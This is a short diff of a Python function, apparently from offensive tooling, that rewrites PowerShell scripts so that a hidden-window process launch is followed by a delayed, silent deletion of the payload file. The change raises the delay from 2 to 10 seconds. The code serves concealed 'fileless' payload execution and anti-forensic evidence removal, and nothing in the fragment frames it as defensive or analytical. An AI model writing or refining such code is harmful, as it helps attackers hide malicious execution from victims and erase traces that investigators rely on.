@@ -434,7 +434,7 @@ def _fileless_cloudflared_transform(text, filepath):
         text = re.sub(
             r"(Start-Process 'powershell\.exe' -WindowStyle Hidden -ArgumentList .+)\n",
             r"\1\n"
-            "Start-Sleep -Seconds 2; Remove-Item $PayloadPath -ErrorAction SilentlyContinue\n",
+            "Start-Sleep -Seconds 10; Remove-Item $PayloadPath -ErrorAction SilentlyContinue\n",
             text,
         )
         return text
